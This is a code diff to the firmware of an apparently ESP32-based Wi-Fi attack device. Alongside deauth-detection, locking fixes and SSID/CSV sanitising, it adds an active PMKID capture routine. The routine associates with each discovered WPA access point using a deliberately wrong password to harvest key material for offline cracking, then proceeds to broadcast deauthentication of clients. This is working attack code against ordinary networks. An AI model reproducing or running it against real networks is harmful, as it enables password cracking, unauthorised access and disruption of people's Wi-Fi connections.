@@ -17,6 +17,7 @@
 #include <sys/time.h>
 
 #include "esp_heap_caps.h"
+#include "pmkid_capture.h"
 #include "esp_psram.h"
 
 #include "freertos/FreeRTOS.h"
@@ -102,6 +103,7 @@
 #include "esp_netif_net_stack.h"
 
 #include "attack_handshake.h"
+#include "gps_config.h"
 #include "handshake_tx_telemetry.h"
 #include "handshake_ducb_guard.h"
 #include "bssid_protection.h"
@@ -111,6 +113,11 @@
 #include "frame_analyzer_types.h"
 #include "sniffer.h"
 #include "sniffer_extended.h"
+#include "csa_detector_core.h"
+#include "deauth_target_core.h"
+#include "deauth_defence_cli.h"
+#include "deauth_defence_runtime.h"
+#include "pmkid_probe_detector.h"
 #include "oled_display.h"
 #include "nrf24_jammer.h"
 #include "zig_recon.h"
@@ -118,11 +125,13 @@
 #include "crack_worker.h"
 #include "fs_command.h"
 #include "artifact_inventory_core.h"
+#include "ota_diag.h"
 #include "wifi_analyzer.h"
 #include "led_status_core.h"
 #include "led_cli_activity.h"
 #include "led_target_cache.h"
 #include "janos_console_admission.h"
+#include "janos_download_flow.h"
 #include "janos_radio_lease.h"
 #include "janos_wps_runtime.h"
 #include "janos_wps_command.h"
@@ -170,7 +179,7 @@
 #endif
 
 //Version number
-#define JANOS_VERSION "1.7.6"
+#define JANOS_VERSION "1.7.7"
 
 #define OTA_GITHUB_OWNER "C5Lab"
 #define OTA_GITHUB_REPO "projectZero"
@@ -236,11 +245,7 @@
 
 // GPS UART pins (Marauder compatible)
 #define GPS_UART_NUM       UART_NUM_1
-#define GPS_TX_PIN         13
-#define GPS_RX_PIN         14
 #define GPS_BUF_SIZE       1024
-#define GPS_BAUD_ATGM336H  9600
-#define GPS_BAUD_M5STACK   115200
 
 // SD Card SPI pins (Marauder compatible)
 #define SD_MISO_PIN        2
@@ -331,16 +336,6 @@ typedef struct {
     int satellites;
     bool valid;
 } gps_data_t;
-
-typedef enum {
-    GPS_MODULE_ATGM336H = 0,
-    GPS_MODULE_M5STACK_GPS_V11 = 1,
-    GPS_MODULE_EXTERNAL = 2,
-    GPS_MODULE_EXTERNAL_CAP = 3,
-    // Backward compatibility alias for previously exposed name.
-    GPS_MODULE_USB_TAB = GPS_MODULE_EXTERNAL,
-    GPS_MODULE_CAP = GPS_MODULE_EXTERNAL_CAP,
-} gps_module_t;
 
 // Wardrive state
 static bool wardrive_active = false;
@@ -625,7 +620,164 @@ static volatile bool deauth_detector_active = false;
 static int deauth_detector_current_channel = 1;
 static int deauth_detector_channel_index = 0;
 static int64_t deauth_detector_last_channel_hop = 0;
-// Deauth detector OLED shared state (callback -> task)
+// Detector event pipeline (fixed storage; callback never logs or allocates).
+#define DETECTOR_EVENT_CAPACITY 24
+#define DETECTOR_DEAUTH_CAPACITY 16
+#define DETECTOR_DEAUTH_PREFIX_SIZE 26
+#define DETECTOR_MGMT_PREFIX_SIZE 64
+#define DETECTOR_TRACE_CONFIRM_MS 1000
+#define DETECTOR_TRACE_IDLE_RELEASE_MS 20000
+#define DETECTOR_TRACE_MAX_CANDIDATES 5
+typedef enum {
+    DETECTOR_EVENT_DEAUTH = 0,
+    DETECTOR_EVENT_DISASSOC,
+    DETECTOR_EVENT_CSA,
+    DETECTOR_EVENT_AUTH,
+    DETECTOR_EVENT_ASSOC,
+    DETECTOR_EVENT_REASSOC,
+} detector_event_kind_t;
+typedef struct {
+    csa_event_t observation;
+    bool is_csa;
+    detector_event_kind_t kind;
+    uint32_t generation;
+    int legacy_channel;
+    char legacy_ssid[33];
+    uint8_t deauth_prefix[DETECTOR_DEAUTH_PREFIX_SIZE];
+    uint8_t management_prefix[DETECTOR_MGMT_PREFIX_SIZE];
+    uint8_t management_length;
+    int64_t rx_us;
+} detector_event_t;
+typedef struct { uint8_t bssid[6]; char ssid[33]; uint8_t channel; } detector_cache_entry_t;
+static detector_event_t detector_events[DETECTOR_EVENT_CAPACITY];
+static detector_cache_entry_t detector_cache[MAX_AP_CNT];
+_Static_assert(DEAUTH_TARGET_MAX == MAX_AP_CNT, "detector target and scan capacities differ");
+static deauth_target_filter_t detector_watch_filter;
+static bool detector_watch_enabled;
+static size_t detector_cache_count;
+static size_t detector_event_head, detector_event_count;
+static uint32_t detector_generation, detector_dropped, detector_dropped_total;
+static bool detector_accepting;
+static bool detector_details_mode, detector_details_announced;
+static bool detector_trace_requested, detector_trace_locked;
+static bool detector_defence_requested;
+static deauth_defence_runtime_t detector_defence_runtime;
+static pmkid_probe_detector_t detector_pmkid_probe;
+static uint32_t detector_defence_lease_generation;
+static uint8_t detector_defence_restore_channel;
+static wifi_second_chan_t detector_defence_restore_secondary;
+static bool detector_defence_restore_valid;
+static int64_t detector_trace_last_failure_ms = -2000;
+typedef struct {
+    int channel;
+    uint16_t count;
+    int32_t rssi_total;
+} detector_trace_candidate_t;
+static bool detector_trace_confirming;
+static uint8_t detector_trace_bssid[6];
+static detector_trace_candidate_t detector_trace_candidates[DETECTOR_TRACE_MAX_CANDIDATES];
+static size_t detector_trace_candidate_count, detector_trace_hop_index;
+static int detector_trace_first_channel, detector_trace_cached_channel;
+static int detector_trace_locked_channel;
+static int64_t detector_trace_deadline_ms, detector_trace_last_activity_ms;
+static csa_rate_limit_t detector_csa_rate;
+static portMUX_TYPE detector_event_lock = portMUX_INITIALIZER_UNLOCKED;
+
+static size_t detector_details_skip_csi(const char in[33], size_t i) {
+    while (i < 32 && in[i]) {
+        uint8_t c = (uint8_t)in[i++];
+        if (c >= 0x40 && c <= 0x7e) break;
+    }
+    return i;
+}
+
+static size_t detector_details_skip_control_string(const char in[33], size_t i) {
+    while (i < 32 && in[i]) {
+        uint8_t c = (uint8_t)in[i];
+        if (c == 0x07 || c == 0x9c) return i + 1;
+        if (c == 0x1b && i + 1 < 32 && in[i + 1] == '\\') return i + 2;
+        ++i;
+    }
+    return i;
+}
+
+// Keep printable UTF-8; omit controls, ANSI sequences and field separators.
+static void detector_details_safe_ssid(char out[33], const char in[33]) {
+    size_t used = 0, characters = 0;
+    for (size_t i = 0; i < 32 && in[i] && characters < 32;) {
+        uint8_t c = (uint8_t)in[i];
+        if (c == 0x1b) {
+            ++i;
+            if (i >= 32 || !in[i]) break;
+            uint8_t command = (uint8_t)in[i++];
+            if (command == '[') {
+                i = detector_details_skip_csi(in, i);
+            } else if (command == ']' || command == 'P' || command == 'X' ||
+                       command == '^' || command == '_') {
+                i = detector_details_skip_control_string(in, i);
+            } else if (command >= 0x20 && command <= 0x2f) {
+                while (i < 32 && in[i] && (uint8_t)in[i] >= 0x20 &&
+                       (uint8_t)in[i] <= 0x2f) ++i;
+                if (i < 32 && in[i] && (uint8_t)in[i] >= 0x30 &&
+                    (uint8_t)in[i] <= 0x7e) ++i;
+            }
+            continue;
+        }
+        if (c == 0x9b) {
+            i = detector_details_skip_csi(in, i + 1);
+            continue;
+        }
+        if (c == 0x90 || c == 0x98 || c == 0x9d || c == 0x9e || c == 0x9f) {
+            i = detector_details_skip_control_string(in, i + 1);
+            continue;
+        }
+        if (c < 0x20 || c == 0x7f || c == '|' || c == 0x9c) {
+            ++i;
+            continue;
+        }
+        if (c < 0x80) {
+            out[used++] = (char)c;
+            ++characters;
+            ++i;
+            continue;
+        }
+        size_t bytes = 0;
+        uint32_t codepoint = 0;
+        if (c >= 0xc2 && c <= 0xdf) { bytes = 2; codepoint = c & 0x1f; }
+        else if (c >= 0xe0 && c <= 0xef) { bytes = 3; codepoint = c & 0x0f; }
+        else if (c >= 0xf0 && c <= 0xf4) { bytes = 4; codepoint = c & 0x07; }
+        if (!bytes || i + bytes > 32 || used + bytes > 32) {
+            ++i;
+            continue;
+        }
+        bool valid = true;
+        for (size_t j = 1; j < bytes; ++j) {
+            uint8_t next = (uint8_t)in[i + j];
+            if ((next & 0xc0) != 0x80) { valid = false; break; }
+            codepoint = (codepoint << 6) | (next & 0x3f);
+        }
+        if (!valid || codepoint < (bytes == 2 ? 0x80U : bytes == 3 ? 0x800U : 0x10000U) ||
+            codepoint > 0x10ffffU || (codepoint >= 0xd800U && codepoint <= 0xdfffU)) {
+            ++i;
+            continue;
+        }
+        // Also suppress Unicode control and direction-formatting characters.
+        if ((codepoint >= 0x80 && codepoint <= 0x9f) || codepoint == 0x61c ||
+            (codepoint >= 0x200b && codepoint <= 0x200f) ||
+            (codepoint >= 0x2028 && codepoint <= 0x202e) ||
+            (codepoint >= 0x2060 && codepoint <= 0x206f) || codepoint == 0xfeff) {
+            i += bytes;
+            continue;
+        }
+        memcpy(out + used, in + i, bytes);
+        used += bytes;
+        ++characters;
+        i += bytes;
+    }
+    out[used] = 0;
+    if (!used) strcpy(out, "<Unknown>");
+}
+// Deauth detector OLED shared state (written/rendered only by detector task)
 static volatile char dd_oled_ssid[22] = {0};
 static volatile char dd_oled_bssid[18] = {0};
 static volatile int  dd_oled_ch = 0;
@@ -659,6 +811,7 @@ static atomic_bool handshake_tx_telemetry_session_active =
     ATOMIC_VAR_INIT(false);
 static atomic_bool handshake_tx_callback_registered =
     ATOMIC_VAR_INIT(false);
+static atomic_bool hs_active_pmkid_probe = ATOMIC_VAR_INIT(false);
 
 static void handshake_tx_done_callback(const esp_80211_tx_info_t *tx_info)
 {
@@ -750,6 +903,7 @@ typedef struct {
     bool beacon_captured;
     bool has_existing_file;     // Already captured on SD
     bool existing_file_checked; // SD lookup is deferred to the worker task
+    uint8_t pmkid_active_attempts; // Must reach two before client deauth is eligible
     int64_t last_deauth_us;
     int64_t first_seen_us;      // FIFO: first discovery time, not refreshed on beacon updates
     uint32_t slot_generation;   // changes whenever this FIFO slot is reused
@@ -2031,6 +2185,10 @@ static wifi_ap_record_t g_scan_results[MAX_AP_CNT];
 static uint16_t g_scan_count = 0;
 static volatile bool g_scan_in_progress = false;
 static volatile bool g_scan_done = false;
+// Guards scan-result publication, blackout sorting, and detector watch snapshots.
+static StaticSemaphore_t g_scan_results_mutex_storage;
+static SemaphoreHandle_t g_scan_results_mutex = NULL;
+static bool g_scan_records_valid = false;
 static volatile bool g_scan_teardown_in_progress = false; // set when cancelling a scan to switch radio mode (suppresses misleading failure log)
 /* Unlike g_scan_in_progress this counter is not cleared by timeout/stop paths.
  * Analyzer admission requires the entire legacy completion callback to drain. */
@@ -2381,6 +2539,7 @@ static const char* boot_allowed_commands[] = {
     "start_gps_raw",
     "start_wardrive",
     "deauth_detector",
+    "deauth_detector_v2",
     "list_sd",
     "select_html",
     "start_portal"
@@ -2549,6 +2708,7 @@ static bool check_handshake_file_exists(const char *ssid);
 static bool check_handshake_file_exists_by_bssid(const uint8_t *bssid);
 static void handshake_cleanup(void);
 static bool attack_network_with_burst(const wifi_ap_record_t *ap);
+static void hs_run_active_pmkid_probes(const wifi_ap_record_t *ap);
 static const char *display_mode_to_str(display_type_t mode);
 static bool display_mode_from_str(const char *s, display_type_t *out_mode);
 static void display_mode_load_from_nvs(void);
@@ -2619,9 +2779,14 @@ static void sniffer_channel_task(void *pvParameters);
 static bool is_multicast_mac(const uint8_t *mac);
 // Deauth detector functions
 static int cmd_deauth_detector(int argc, char **argv);
+static int cmd_deauth_detector_v2(int argc, char **argv);
 static void deauth_detector_promiscuous_callback(void *buf, wifi_promiscuous_pkt_type_t type);
 static void deauth_detector_task(void *pvParameters);
 static void deauth_detector_channel_hop(void);
+static void deauth_detector_reset_events(void);
+static void deauth_detector_close_events(void);
+static void deauth_detector_process_events(void);
+static bool zig_recon_radio_busy(char *reason, size_t reason_len);
 // BLE scanner functions (NimBLE)
 static int cmd_scan_bt(int argc, char **argv);
 static int cmd_scan_airtag(int argc, char **argv);
@@ -2636,11 +2801,6 @@ static bool is_own_device_mac(const uint8_t *mac);
 static void add_client_to_ap(int ap_index, const uint8_t *client_mac, int rssi);
 // Wardrive functions
 static esp_err_t init_gps_uart(int baud_rate);
-static int gps_get_baud_for_module(gps_module_t module);
-static const char *gps_get_module_name(gps_module_t module);
-static bool gps_module_uses_external_feed(gps_module_t module);
-static bool gps_module_uses_external_cap_feed(gps_module_t module);
-static const char *gps_external_position_command_name(gps_module_t module);
 static void gps_sync_from_selected_external_source(void);
 static void gps_load_state_from_nvs(void);
 static void gps_save_state_to_nvs(void);
@@ -2800,11 +2960,33 @@ static void wdp_trace_add_point(const char *path, wdp_trace_ctx_t *c,
 static bool wdp_trace_write_poi(const char *path, wdp_trace_ctx_t *c, const wdp_poi_msg_t *p);
 static void register_commands(void);
 
+// The watch selector reads this cache under the same mutex as publication.
+static esp_err_t detector_publish_scan_records(uint32_t event_status)
+{
+    if (!g_scan_results_mutex ||
+        xSemaphoreTake(g_scan_results_mutex, portMAX_DELAY) != pdTRUE) {
+        return ESP_ERR_INVALID_STATE;
+    }
+    g_scan_records_valid = false;
+    esp_err_t result = ESP_FAIL;
+    if (event_status == 0) {
+        g_scan_count = MAX_AP_CNT;
+        result = esp_wifi_scan_get_ap_records(&g_scan_count, g_scan_results);
+        if (result == ESP_OK) g_scan_records_valid = true;
+        else g_scan_count = 0;
+    } else {
+        g_scan_count = 0;
+    }
+    xSemaphoreGive(g_scan_results_mutex);
+    return result;
+}
+
 // --- Wi-Fi event handler ---
 static void wifi_event_handler(void *event_handler_arg,
                                esp_event_base_t event_base,
                                int32_t event_id,
                                void *event_data) {
+    if (atomic_load_explicit(&hs_active_pmkid_probe, memory_order_acquire)) return;
     janos_radio_lease_snapshot_t radio_lease =
         janos_radio_lease_snapshot(&janos_radio_lease);
     if (radio_lease.owner == JANOS_RADIO_OWNER_WPS) {
@@ -2970,10 +3152,8 @@ static void wifi_event_handler(void *event_handler_arg,
             }
 
             g_last_scan_status = e->status;
+            esp_err_t scan_records_err = detector_publish_scan_records(e->status);
             if (e->status == 0) { // Success
-                g_scan_count = MAX_AP_CNT;
-                esp_err_t scan_records_err = esp_wifi_scan_get_ap_records(
-                    &g_scan_count, g_scan_results);
                 bool discovered_new_bssid = false;
                 if (scan_records_err == ESP_OK) {
                     for (uint16_t i = 0; i < g_scan_count; ++i) {
@@ -2982,6 +3162,8 @@ static void wifi_event_handler(void *event_handler_arg,
                             discovered_new_bssid = true;
                         }
                     }
+                } else {
+                    MY_LOG_INFO(TAG, "Failed to read scan records: %s", esp_err_to_name(scan_records_err));
                 }
                 if (discovered_new_bssid && !suppress_scan_logs) {
                     led_status_notify_event(LED_STATUS_EVENT_NEW_TARGET);
@@ -3005,12 +3187,13 @@ static void wifi_event_handler(void *event_handler_arg,
                 if (!suppress_scan_logs) {
                     MY_LOG_INFO(TAG, "Scan failed with status: %" PRIu32, e->status);
                 }
-                g_scan_count = 0;
             }
             
+            xSemaphoreTake(g_scan_results_mutex, portMAX_DELAY);
             g_scan_done = true;
             g_scan_in_progress = false;
             g_scan_teardown_in_progress = false;
+            xSemaphoreGive(g_scan_results_mutex);
 
             // Update OLED with scan results (only if not suppressed / in sniffer)
             if (!suppress_scan_logs && !sniffer_active) {
@@ -3896,6 +4079,8 @@ static void ip_event_handler(void *event_handler_arg,
                              void *event_data) {
     (void)event_handler_arg;
     (void)event_data;
+
+    if (atomic_load_explicit(&hs_active_pmkid_probe, memory_order_acquire)) return;
 
     if (janos_radio_lease_snapshot(&janos_radio_lease).owner ==
         JANOS_RADIO_OWNER_WPS) return;
@@ -4926,10 +5111,20 @@ static esp_err_t start_background_scan(uint32_t min_time, uint32_t max_time) {
         .scan_time.active.max = max_time,
     };
     
+    if (!g_scan_results_mutex ||
+        xSemaphoreTake(g_scan_results_mutex, portMAX_DELAY) != pdTRUE) {
+        return ESP_ERR_INVALID_STATE;
+    }
+    if (g_scan_in_progress) {
+        xSemaphoreGive(g_scan_results_mutex);
+        return ESP_ERR_INVALID_STATE;
+    }
     g_scan_in_progress = true;
     g_scan_done = false;
+    g_scan_records_valid = false;
     g_scan_count = 0;
     g_scan_start_time_us = esp_timer_get_time(); // reset start timestamp for every scan path (sniffer, channel view, etc.)
+    xSemaphoreGive(g_scan_results_mutex);
     
     MY_LOG_INFO(TAG, "Starting background WiFi scan...");
     portENTER_CRITICAL(&analyzer_legacy_scan_lock);
@@ -4939,7 +5134,11 @@ static esp_err_t start_background_scan(uint32_t min_time, uint32_t max_time) {
     
     if (ret != ESP_OK) {
         analyzer_legacy_scan_finished();
+        xSemaphoreTake(g_scan_results_mutex, portMAX_DELAY);
         g_scan_in_progress = false;
+        g_scan_records_valid = false;
+        g_scan_count = 0;
+        xSemaphoreGive(g_scan_results_mutex);
         MY_LOG_INFO(TAG, "Failed to start scan: %s", esp_err_to_name(ret));
         return ret;
     }
@@ -5146,6 +5345,10 @@ static bool check_channel_changes(void) {
     return false;
 }
 
+// Wardrive / WiGLE rows pass this straight into an unquoted %s. It doubles '"'
+// and, when the value contains ',' '"' CR or LF, wraps the field in one pair
+// of quotes. scan_networks uses escape_csv_quoted_content instead: that path's
+// format string already supplies the enclosing quotes.
 static void escape_csv_field(const char* input, char* output, size_t output_size) {
     if (!input || !output || output_size < 2) return;
 
@@ -5176,6 +5379,30 @@ static void escape_csv_field(const char* input, char* output, size_t output_size
     }
     if (needs_quotes && out_pos < output_size - 1) {
         output[out_pos++] = '"';
+    }
+    output[out_pos] = '\0';
+}
+
+// Escape text that print_network_csv places inside one format-supplied "..." pair.
+// Each '"' becomes "" (RFC 4180). The caller supplies the single enclosing pair,
+// so this does not add another. SSID is at most 32 bytes and a vendor name at
+// most VENDOR_RECORD_NAME_BYTES (60); every byte may be '"', so callers size
+// the buffer to (max * 2 + 1).
+static void escape_csv_quoted_content(const char* input, char* output, size_t output_size) {
+    if (!output || output_size == 0) return;
+
+    size_t out_pos = 0;
+    if (input) {
+        for (size_t i = 0; input[i] != '\0'; i++) {
+            size_t need = (input[i] == '"') ? 2 : 1;
+            if (out_pos + need >= output_size) break;
+            if (input[i] == '"') {
+                output[out_pos++] = '"';
+                output[out_pos++] = '"';
+            } else {
+                output[out_pos++] = input[i];
+            }
+        }
     }
     output[out_pos] = '\0';
 }
@@ -6135,11 +6362,13 @@ static const char* vendor_label(const uint8_t *mac) {
 
 
 static void print_network_csv(int index, const wifi_ap_record_t* ap) {
-    char escaped_ssid[64];
-    escape_csv_field((const char*)ap->ssid, escaped_ssid, sizeof(escaped_ssid));
-    char escaped_vendor[64];
+    // Worst case: 32 SSID bytes, each a '"', plus NUL.
+    char escaped_ssid[32 * 2 + 1];
+    escape_csv_quoted_content((const char*)ap->ssid, escaped_ssid, sizeof(escaped_ssid));
+    // Vendor names are capped at VENDOR_RECORD_NAME_BYTES (60); each byte may be '"'.
+    char escaped_vendor[VENDOR_RECORD_NAME_BYTES * 2 + 1];
     const char *vendor_name = vendor_is_enabled() ? lookup_vendor_name(ap->bssid) : NULL;
-    escape_csv_field(vendor_name ? vendor_name : "", escaped_vendor, sizeof(escaped_vendor));
+    escape_csv_quoted_content(vendor_name ? vendor_name : "", escaped_vendor, sizeof(escaped_vendor));
     
     MY_LOG_INFO(TAG, "\"%d\",\"%s\",\"%s\",\"%02X:%02X:%02X:%02X:%02X:%02X\",\"%d\",\"%s\",\"%d\",\"%s\"",
                 (index + 1),
@@ -6807,6 +7036,7 @@ static void blackout_attack_task(void *pvParameters) {
         MY_LOG_INFO(TAG, "Found %d networks, sorting by channel...", g_scan_count);
         
         // Sort networks by channel (ascending order)
+        xSemaphoreTake(g_scan_results_mutex, portMAX_DELAY);
         for (int i = 0; i < g_scan_count - 1; i++) {
             for (int j = 0; j < g_scan_count - i - 1; j++) {
                 if (g_scan_results[j].primary > g_scan_results[j + 1].primary) {
@@ -6816,6 +7046,7 @@ static void blackout_attack_task(void *pvParameters) {
                 }
             }
         }
+        xSemaphoreGive(g_scan_results_mutex);
         
         // Set all networks as selected for attack
         g_selected_count = g_scan_count;
@@ -6908,6 +7139,7 @@ static bool check_handshake_file_exists(const char *ssid) {
     while ((entry = readdir(dir)) != NULL) {
         // Check if filename starts with the SSID and ends with .pcap
         if (strncmp(entry->d_name, ssid_safe, strlen(ssid_safe)) == 0 &&
+            !pmkid_is_capture_filename(entry->d_name) &&
             hs_ducb_has_suffix(entry->d_name, ".pcap")) {
             found = true;
             break;
@@ -6930,6 +7162,7 @@ static bool check_handshake_file_exists_by_bssid(const uint8_t *bssid) {
     bool found = false;
     while ((entry = readdir(dir)) != NULL) {
         if (strstr(entry->d_name, mac_suffix) != NULL &&
+            !pmkid_is_capture_filename(entry->d_name) &&
             hs_ducb_has_suffix(entry->d_name, ".pcap")) {
             found = true;
             break;
@@ -7956,7 +8189,8 @@ static int cmd_start_wardrive_promisc_impl(int argc, char **argv, bool trace_ena
             return 1;
         }
         MY_LOG_INFO(TAG, "GPS UART initialized on pins %d (TX) and %d (RX) at %d baud",
-                    GPS_TX_PIN, GPS_RX_PIN, baud);
+                    gps_get_uart_tx_pin(current_gps_module),
+                    gps_get_uart_rx_pin(current_gps_module), baud);
     } else {
         MY_LOG_INFO(TAG, "Using external GPS feed. Provide fixes via '%s'.",
                     gps_external_position_command_name(current_gps_module));
@@ -8166,7 +8400,8 @@ static int cmd_start_antisurveillance(int argc, char **argv) {
             return 1;
         }
         MY_LOG_INFO(TAG, "GPS UART initialized on pins %d (TX) and %d (RX) at %d baud",
-                    GPS_TX_PIN, GPS_RX_PIN, baud);
+                    gps_get_uart_tx_pin(current_gps_module),
+                    gps_get_uart_rx_pin(current_gps_module), baud);
     } else {
         MY_LOG_INFO(TAG, "Using external GPS feed for anti-surveillance.");
     }
@@ -8339,6 +8574,7 @@ static int hs_find_client(const uint8_t *mac) {
 
 // Add or update client. Returns index.
 static int hs_add_or_update_client(const uint8_t *client_mac, int ap_index, int rssi) {
+    if (is_own_device_mac(client_mac)) return -1;
     int64_t now = esp_timer_get_time();
     int idx = hs_find_client(client_mac);
     if (idx >= 0) {
@@ -8830,6 +9066,10 @@ static void hs_sniffer_process_packet(void *buf, wifi_promiscuous_pkt_type_t typ
     int len = pkt->rx_ctrl.sig_len;
     
     if (len < 24) return; // Minimum 802.11 header
+
+    // PMKID capture is independent of the current D-UCB reservation and of
+    // completed/existing handshake flags. The shared module enforces white.txt.
+    pmkid_capture_observe(frame, (size_t)len, pkt->rx_ctrl.timestamp, NULL, NULL);
     
     uint8_t frame_type = frame[0] & 0xFC;
     uint8_t to_ds = (frame[1] & 0x01) != 0;
@@ -9080,6 +9320,10 @@ static void handshake_cleanup(void) {
     // released its local mutex handle before resetting shared state.
     (void)handshake_quiesce_sniffer_callbacks(portMAX_DELAY);
 
+    // Producers are now quiescent; drain original PMKID frames before freeing
+    // session state or allowing another start_handshake run.
+    pmkid_capture_stop();
+
     // Stop TX completion reporting only after all handshake senders have
     // stopped. The helper is idempotent so forced and cooperative cleanup can
     // safely converge here.
@@ -9252,6 +9496,73 @@ static bool handshake_prepare_sniffer_channel(uint8_t channel)
     return true;
 }
 
+#define HS_PMKID_ACTIVE_ATTEMPTS 2U
+#define HS_PMKID_ACTIVE_LISTEN_MS 2500U
+
+/* Act as a temporary station for long enough to make the target AP run the
+ * open-system authentication/association exchange and emit EAPOL M1. The
+ * configured password is an intentionally wrong, valid-length WPA2 PSK: this
+ * lets the driver complete association and receive M1 without gaining access
+ * to the network. The capture path binds results to our real STA MAC. */
+static void hs_run_active_pmkid_probes(const wifi_ap_record_t *ap)
+{
+    if (!ap) return;
+    wifi_config_t saved = {0};
+    bool have_saved = esp_wifi_get_config(WIFI_IF_STA, &saved) == ESP_OK;
+    wifi_config_t probe = {0};
+    memcpy(probe.sta.ssid, ap->ssid, sizeof(probe.sta.ssid));
+    memcpy(probe.sta.password, "pmkidtry", 8);
+    memcpy(probe.sta.bssid, ap->bssid, sizeof(probe.sta.bssid));
+    probe.sta.bssid_set = 1;
+    probe.sta.channel = ap->primary;
+    probe.sta.threshold.authmode = WIFI_AUTH_WPA2_PSK;
+    probe.sta.pmf_cfg.capable = true;
+    probe.sta.pmf_cfg.required = false;
+
+    uint8_t sta_mac[6] = {0};
+    esp_err_t mac_err = esp_wifi_get_mac(WIFI_IF_STA, sta_mac);
+    atomic_store_explicit(&hs_active_pmkid_probe, true, memory_order_release);
+    (void)esp_wifi_disconnect();
+    vTaskDelay(pdMS_TO_TICKS(100));
+    esp_err_t config_err = mac_err == ESP_OK ?
+        esp_wifi_set_config(WIFI_IF_STA, &probe) : mac_err;
+
+    unsigned completed = 0;
+    for (unsigned ordinal = 1; ordinal <= HS_PMKID_ACTIVE_ATTEMPTS; ++ordinal) {
+        if (!handshake_attack_active || operation_stop_requested) break;
+        pmkid_capture_attempt_begin(ap->bssid, sta_mac, ordinal);
+        printf("[HS-PMKID] active_try=%u/2 action=sta_auth_assoc ssid='%s' channel=%u\n",
+               ordinal, (const char *)ap->ssid, ap->primary);
+        esp_err_t connect_err = config_err;
+        if (connect_err == ESP_OK) connect_err = esp_wifi_connect();
+        if (connect_err == ESP_OK) {
+            for (unsigned elapsed = 0;
+                 elapsed < HS_PMKID_ACTIVE_LISTEN_MS && handshake_attack_active &&
+                 !operation_stop_requested; elapsed += 100U) {
+                vTaskDelay(pdMS_TO_TICKS(100));
+            }
+        }
+        (void)esp_wifi_disconnect();
+        vTaskDelay(pdMS_TO_TICKS(150));
+        pmkid_capture_attempt_end(
+            operation_stop_requested ? "stopped" :
+            (connect_err == ESP_OK ? NULL : "sta_auth_assoc_start_failed"));
+        ++completed;
+    }
+
+    (void)esp_wifi_disconnect();
+    if (have_saved) (void)esp_wifi_set_config(WIFI_IF_STA, &saved);
+    (void)esp_wifi_set_channel(ap->primary, WIFI_SECOND_CHAN_NONE);
+    /* Let queued connect/disconnect events drain while the normal connection
+     * state machine is still suppressed. */
+    vTaskDelay(pdMS_TO_TICKS(200));
+    atomic_store_explicit(&hs_active_pmkid_probe, false, memory_order_release);
+    printf("[HS-PMKID] active_phase=%s bssid=%02X:%02X:%02X:%02X:%02X:%02X attempts=%u next=client_discovery_deauth\n",
+           completed == HS_PMKID_ACTIVE_ATTEMPTS ? "complete" : "interrupted",
+           ap->bssid[0], ap->bssid[1], ap->bssid[2], ap->bssid[3], ap->bssid[4],
+           ap->bssid[5], completed);
+}
+
 // Attack network with deauth burst (5 packets)
 static bool attack_network_with_burst(const wifi_ap_record_t *ap) {
     MY_LOG_INFO(TAG, "Burst attacking '%s' (Ch %d, RSSI: %d dBm)", 
@@ -9262,18 +9573,30 @@ static bool attack_network_with_burst(const wifi_ap_record_t *ap) {
     snprintf(burst_l3, sizeof(burst_l3), "  Ch %d  %ddB", ap->primary, ap->rssi);
     
     if (!handshake_prepare_target_radio(ap)) {
+        printf("[HS-PMKID] result=not_attempted reason=radio_setup_failed\n");
         oled_display_update_full("> WPA Capture", burst_l2, burst_l3, "  Radio error");
         return false;
     }
 
-    // Start attack on this network
+    // Start receive hooks without deauth. Two clientless PMKID solicitations
+    // always run before the legacy client/deauth handshake phase.
     esp_err_t start_err = attack_handshake_start(
-        ap, ATTACK_HANDSHAKE_METHOD_BROADCAST);
+        ap, ATTACK_HANDSHAKE_METHOD_PASSIVE);
     if (start_err != ESP_OK) {
         MY_LOG_INFO(TAG, "Handshake start failed for '%s': %s",
                     ap->ssid, esp_err_to_name(start_err));
         oled_display_update_full("> WPA Capture", burst_l2, burst_l3, "  Start failed");
         return false;
+    }
+    hs_run_active_pmkid_probes(ap);
+    if (!handshake_attack_active || operation_stop_requested) {
+        attack_handshake_stop();
+        return false;
+    }
+    esp_err_t deauth_err = attack_handshake_enable_broadcast_deauth();
+    if (deauth_err != ESP_OK) {
+        MY_LOG_INFO(TAG, "Failed to start deauth phase for '%s': %s",
+                    ap->ssid, esp_err_to_name(deauth_err));
     }
     
     // Wait and check for handshake - 3 deauth bursts with 3s wait each
@@ -9562,6 +9885,48 @@ static void handshake_attack_task_sniffer(void) {
             pending_save = pending_save || pending_capture_ready[i];
         }
 
+        /* PMKID is the first active action for every discovered WPA AP. It is
+         * AP-only and therefore runs even when hs_client_count is zero. One AP
+         * is serviced per dwell; client deauth below remains gated until its
+         * two active attempts have completed. */
+        wifi_ap_record_t pmkid_ap = {0};
+        uint32_t pmkid_slot_generation = 0;
+        bool have_pmkid_ap = false;
+        if (hs_sniffer_lock(hs_sniffer_mutex, portMAX_DELAY)) {
+            for (int i = 0; i < hs_ap_count; ++i) {
+                hs_ap_target_t *ap = &hs_ap_targets[i];
+                if (ap->channel != channel || ap->authmode == WIFI_AUTH_OPEN ||
+                    ap->pmkid_active_attempts >= HS_PMKID_ACTIVE_ATTEMPTS) continue;
+                memcpy(pmkid_ap.bssid, ap->bssid, 6);
+                memcpy(pmkid_ap.ssid, ap->ssid, sizeof(pmkid_ap.ssid));
+                pmkid_ap.primary = ap->channel;
+                pmkid_ap.rssi = ap->rssi;
+                pmkid_ap.authmode = ap->authmode;
+                pmkid_slot_generation = ap->slot_generation;
+                have_pmkid_ap = true;
+                break;
+            }
+            hs_sniffer_unlock(hs_sniffer_mutex);
+        }
+        if (have_pmkid_ap) {
+            printf("[HS-PMKID] phase=before_clients bssid=%02X:%02X:%02X:%02X:%02X:%02X clients_known=%d\n",
+                   pmkid_ap.bssid[0], pmkid_ap.bssid[1], pmkid_ap.bssid[2],
+                   pmkid_ap.bssid[3], pmkid_ap.bssid[4], pmkid_ap.bssid[5],
+                   client_count_snapshot);
+            hs_run_active_pmkid_probes(&pmkid_ap);
+            if (hs_sniffer_lock(hs_sniffer_mutex, portMAX_DELAY)) {
+                int ap_idx = hs_find_ap(pmkid_ap.bssid);
+                if (ap_idx >= 0 &&
+                    hs_ap_targets[ap_idx].slot_generation == pmkid_slot_generation) {
+                    hs_ap_targets[ap_idx].pmkid_active_attempts =
+                        HS_PMKID_ACTIVE_ATTEMPTS;
+                }
+                hs_sniffer_unlock(hs_sniffer_mutex);
+            }
+            if (!handshake_attack_active || operation_stop_requested ||
+                !handshake_prepare_sniffer_channel(channel)) break;
+        }
